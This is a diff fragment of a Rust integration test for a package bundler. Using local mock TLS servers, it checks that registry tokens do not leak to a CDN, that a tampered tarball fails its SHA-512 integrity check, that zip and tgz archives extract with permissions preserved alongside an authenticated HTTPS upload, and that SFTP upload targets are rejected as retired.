+            "--keep-tmp".to_string(),
+            "--upload".to_string(),
+            "mock-s3".to_string(),
+        ];
+        run_bundler_with_options(&args, &mut temp_clean, &rt_opts).unwrap();
+
+        reg_thread.join().unwrap();
+        cdn_thread.join().unwrap();
+        s3_thread.join().unwrap();
+
+        assert!(
+            !*cdn_auth_leaked.lock().unwrap(),
+            "Cross-origin CDN must never receive registry Authorization token!"
+        );
+
+        // Verify zero .npmrc files exist in temp directory and executable 0o755 was preserved!
+        let build_tmp = temp_clean.take().unwrap();
+        assert!(!build_tmp.join(".npmrc").exists());
+        assert!(!build_tmp.join("package/.npmrc").exists());
+        #[cfg(unix)]
+        {
+            use std::os::unix::fs::PermissionsExt;
+            let mode = fs::metadata(build_tmp.join("package/bin/boot.sh"))
+                .unwrap()
+                .permissions()
+                .mode()
+                & 0o777;
+            assert_eq!(mode, 0o755);
+        }
+        let _ = fs::remove_dir_all(&build_tmp);
+
+        // Verify uploaded S3 bundle is a valid gzip-compressed tar archive containing inst-npm-1/package.json
+        let (s3_req_line, s3_body) = s3_uploaded_req.lock().unwrap().clone();
+        assert!(s3_req_line.starts_with("PUT /pod-bundles/inst-npm-1-pod.tar.gz?"));
+        assert!(s3_req_line.contains("X-Amz-Signature="));
+        assert_eq!(&s3_body[..2], &[0x1f, 0x8b]);
+
+        let verify_bundle_path = test_root.join("uploaded-s3.tar.gz");
+        let verify_extract_dir = test_root.join("verified-s3-extract");
+        fs::write(&verify_bundle_path, &s3_body).unwrap();
+        safe_extract_tar_gz_file_with_options(
+            &verify_bundle_path,
+            &verify_extract_dir,
+            ArchiveExtractOptions::default(),
+        )
+        .unwrap();
+        assert!(verify_extract_dir.join("inst-npm-1/package.json").exists());
+        assert!(!verify_extract_dir.join("inst-npm-1/.npmrc").exists());
+
+        // --- Part 2: 1-byte tampered npm tarball aborts BEFORE extraction ---
+        let mut tampered_tgz = npm_tgz.clone();
+        let flip_idx = tampered_tgz.len() - 6;
+        tampered_tgz[flip_idx] ^= 0xff;
+
+        let tamper_listener = TcpListener::bind("127.0.0.1:0").unwrap();
+        let tamper_port = tamper_listener.local_addr().unwrap().port();
+        let tamper_tls = Arc::clone(&srv_tls);
+        let tamper_packument =
+            webergency_stack_core::codec::json::to_string(&webergency_stack_core::json!({
+                "name": "tampered-mod",
+                "dist-tags": { "latest": "1.0.0" },
+                "versions": {
+                    "1.0.0": {
+                        "version": "1.0.0",
+                        "dist": {
+                            "tarball": format!("https://127.0.0.1:{}/tampered.tgz", tamper_port),
+                            "integrity": npm_integrity
+                        }
+                    }
+                }
+            }));
+        let tamper_thread = thread::spawn(move || {
+            for _ in 0..2 {
+                let (tcp, _) = tamper_listener.accept().unwrap();
+                let mut tls = TlsStream::accept(tcp, &tamper_tls).unwrap();
+                let (req_line, _, _) = read_http_request_with_body(&mut tls);
+                if req_line.contains("/tampered-mod ") {
+                    let resp = format!(
+                        "HTTP/1.1 200 OK\r\nContent-Type: application/json\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{}",
+                        tamper_packument.len(),
+                        tamper_packument
+                    );
+                    tls.write_all(resp.as_bytes()).unwrap();
+                } else {
+                    let head = format!(
+                        "HTTP/1.1 200 OK\r\nContent-Type: application/gzip\r\nContent-Length: {}\r\nConnection: close\r\n\r\n",
+                        tampered_tgz.len()
+                    );
+                    tls.write_all(head.as_bytes()).unwrap();
+                    tls.write_all(&tampered_tgz).unwrap();
+                }
+                tls.flush().unwrap();
+            }
+        });
+
+        let mut tamper_cfg = cfg.clone();
+        tamper_cfg.npm.registry = Some(format!("https://127.0.0.1:{}", tamper_port));
+        let tamper_rt = BundlerRuntimeOptions {
+            config_override: Some(tamper_cfg),
+            tls_config: Some(client_tls.clone()),
+            use_env_npm_token: false,
+        };
+        let mut tamper_clean = None;
+        let tamper_err = run_bundler_with_options(
+            &[
+                "aether-bundler".to_string(),
+                "tampered-mod@1.0.0".to_string(),
+                "--name".to_string(),
+                "tamper-svc".to_string(),
+                "--id".to_string(),
+                "inst-tamper".to_string(),
+                "--instances-path".to_string(),
+                instances_root.to_str().unwrap().to_string(),
+                "--no-build".to_string(),
+            ],
+            &mut tamper_clean,
+            &tamper_rt,
+        )
+        .unwrap_err();
+        tamper_thread.join().unwrap();
+        assert!(tamper_err.contains("SHA-512 integrity check failed"));
+        assert!(!instances_root.join("inst-tamper").exists());
+        if let Some(p) = tamper_clean {
+            assert!(!p.join("package").exists());
+            let _ = fs::remove_dir_all(p);
+        }
+
+        // --- Part 3: Remote HTTPS .zip & .tgz extraction (preserving 0o755) + Streaming HTTPS PUT upload ---
+        let zip_bytes = build_zip_archive(
+            "repo-main",
+            &[
+                ("aether.yaml", b"name: zip-app\nruntime: node\n", 0o644),
+                ("bin/start.sh", b"#!/bin/sh\necho start\n", 0o755),
+            ],
+        );
+
+        let zip_srv_listener = TcpListener::bind("127.0.0.1:0").unwrap();
+        let zip_srv_port = zip_srv_listener.local_addr().unwrap().port();
+        let zip_srv_tls = Arc::clone(&srv_tls);
+        let http_upload_captured = Arc::new(Mutex::new((
+            Vec::<(String, String)>::new(),
+            Vec::<u8>::new(),
+        )));
+        let http_upload_clone = Arc::clone(&http_upload_captured);
+
+        let zip_and_upload_thread = thread::spawn(move || {
+            // 1. Serve .zip download
+            {
+                let (tcp, _) = zip_srv_listener.accept().unwrap();
+                let mut tls = TlsStream::accept(tcp, &zip_srv_tls).unwrap();
+                let _ = read_http_request_with_body(&mut tls);
+                let head = format!(
+                    "HTTP/1.1 200 OK\r\nContent-Type: application/zip\r\nContent-Length: {}\r\nConnection: close\r\n\r\n",
+                    zip_bytes.len()
+                );
+                tls.write_all(head.as_bytes()).unwrap();
+                tls.write_all(&zip_bytes).unwrap();
+                tls.flush().unwrap();
+            }
+            // 2. Receive HTTPS PUT bundle upload
+            {
+                let (tcp, _) = zip_srv_listener.accept().unwrap();
+                let mut tls = TlsStream::accept(tcp, &zip_srv_tls).unwrap();
+                let (req_line, hdrs, body) = read_http_request_with_body(&mut tls);
+                assert!(req_line.starts_with("PUT /upload/bundle "));
+                *http_upload_clone.lock().unwrap() = (hdrs, body);
+                tls.write_all(
+                    b"HTTP/1.1 201 Created\r\nContent-Length: 0\r\nConnection: close\r\n\r\n",
+                )
+                .unwrap();
+                tls.flush().unwrap();
+            }
+        });
+
+        let mut http_cfg = cfg.clone();
+        let mut custom_hdrs = HashMap::new();
+        custom_hdrs.insert("X-Upload-Auth".to_string(), "token-xyz".to_string());
+        http_cfg.storage.insert(
+            "https-put".to_string(),
+            StorageTarget::Http(HttpStorageConfig {
+                url: format!("https://127.0.0.1:{}/upload/bundle", zip_srv_port),
+                method: Some("PUT".to_string()),
+                headers: Some(custom_hdrs),
+                token: Some("bearer-upload-secret".to_string()),
+            }),
+        );
+        let zip_rt = BundlerRuntimeOptions {
+            config_override: Some(http_cfg),
+            tls_config: Some(client_tls.clone()),
+            use_env_npm_token: false,
+        };
+
+        let mut zip_clean = None;
+        run_bundler_with_options(
+            &[
+                "aether-bundler".to_string(),
+                format!("https://127.0.0.1:{}/releases/app.zip", zip_srv_port),
+                "--name".to_string(),
+                "zip-svc".to_string(),
+                "--id".to_string(),
+                "inst-zip-1".to_string(),
+                "--instances-path".to_string(),
+                instances_root.to_str().unwrap().to_string(),
+                "--no-build".to_string(),
+                "--keep-tmp".to_string(),
+                "--upload".to_string(),
+                "https-put".to_string(),
+            ],
+            &mut zip_clean,
+            &zip_rt,
+        )
+        .unwrap();
+
+        zip_and_upload_thread.join().unwrap();
+
+        let zip_tmp = zip_clean.take().unwrap();
+        #[cfg(unix)]
+        {
+            use std::os::unix::fs::PermissionsExt;
+            let script_mode = fs::metadata(zip_tmp.join("extracted/repo-main/bin/start.sh"))
+                .unwrap()
+                .permissions()
+                .mode()
+                & 0o777;
+            assert_eq!(script_mode, 0o755);
+        }
+        let _ = fs::remove_dir_all(&zip_tmp);
+
+        let (up_hdrs, up_body) = http_upload_captured.lock().unwrap().clone();
+        assert_eq!(
+            up_hdrs
+                .iter()
+                .find(|(k, _)| k == "authorization")
+                .map(|(_, v)| v.as_str()),
+            Some("Bearer bearer-upload-secret")
+        );
+        assert_eq!(
+            up_hdrs
+                .iter()
+                .find(|(k, _)| k == "x-upload-auth")
+                .map(|(_, v)| v.as_str()),
+            Some("token-xyz")
+        );
+        assert_eq!(&up_body[..2], &[0x1f, 0x8b]);
+
+        // Also verify remote HTTPS .tgz archive URL extraction preserving 0o755
+        let remote_tgz_bytes = build_tgz_archive(
+            "release-v1",
+            &[
+                ("aether.yaml", b"name: tgz-app\nruntime: node\n", 0o644),
+                ("bin/entry.sh", b"#!/bin/sh\necho entry\n", 0o755),
+            ],
+        );
+        let tgz_srv_listener = TcpListener::bind("127.0.0.1:0").unwrap();
+        let tgz_srv_port = tgz_srv_listener.local_addr().unwrap().port();
+        let tgz_srv_tls = Arc::clone(&srv_tls);
+        let tgz_thread = thread::spawn(move || {
+            let (tcp, _) = tgz_srv_listener.accept().unwrap();
+            let mut tls = TlsStream::accept(tcp, &tgz_srv_tls).unwrap();
+            let _ = read_http_request_with_body(&mut tls);
+            let head = format!(
+                "HTTP/1.1 200 OK\r\nContent-Type: application/gzip\r\nContent-Length: {}\r\nConnection: close\r\n\r\n",
+                remote_tgz_bytes.len()
+            );
+            tls.write_all(head.as_bytes()).unwrap();
+            tls.write_all(&remote_tgz_bytes).unwrap();
+            tls.flush().unwrap();
+        });
+        let mut tgz_clean = None;
+        run_bundler_with_options(
+            &[
+                "aether-bundler".to_string(),
+                format!("https://127.0.0.1:{}/releases/app.tgz", tgz_srv_port),
+                "--name".to_string(),
+                "tgz-svc".to_string(),
+                "--id".to_string(),
+                "inst-tgz-1".to_string(),
+                "--instances-path".to_string(),
+                instances_root.to_str().unwrap().to_string(),
+                "--no-build".to_string(),
+                "--keep-tmp".to_string(),
+            ],
+            &mut tgz_clean,
+            &zip_rt,
+        )
+        .unwrap();
+        tgz_thread.join().unwrap();
+        let tgz_tmp = tgz_clean.take().unwrap();
+        #[cfg(unix)]
+        {
+            use std::os::unix::fs::PermissionsExt;
+            let script_mode = fs::metadata(tgz_tmp.join("extracted/release-v1/bin/entry.sh"))
+                .unwrap()
+                .permissions()
+                .mode()
+                & 0o777;
+            assert_eq!(script_mode, 0o755);
+        }
+        let _ = fs::remove_dir_all(&tgz_tmp);
+
+        // --- Part 4: Explicit SFTP retirement errors (both named target and sftp:// URL) ---
+        let mut sftp_clean = None;
+        let sftp_err1 = run_bundler_with_options(
+            &[
+                "aether-bundler".to_string(),
+                ".".to_string(),
+                "--name".to_string(),
+                "svc".to_string(),
+                "--upload".to_string(),
+                "retired-sftp".to_string(),
+            ],
+            &mut sftp_clean,
+            &rt_opts,
+        )
+        .unwrap_err();
+        assert!(sftp_err1.contains("retired"));
+        assert!(sftp_err1.contains("\"s3\""));
+        assert!(sftp_err1.contains("\"http\""));
+
+        let sftp_err2 = run_bundler_with_options(
+            &[
+                "aether-bundler".to_string(),
+                ".".to_string(),
+                "--name".to_string(),
+                "svc".to_string(),
+                "--upload".to_string(),
+                "sftp://files.example.com/uploads".to_string(),
+            ],
+            &mut sftp_clean,
+            &rt_opts,
+        )
+        .unwrap_err();
+        assert!(sftp_err2.contains("retired"));
+        assert!(sftp_err2.contains("\"s3\""));
+        assert!(sftp_err2.contains("\"http\""));
+
+        let _ = fs::remove_dir_all(&test_root);
     }
 }
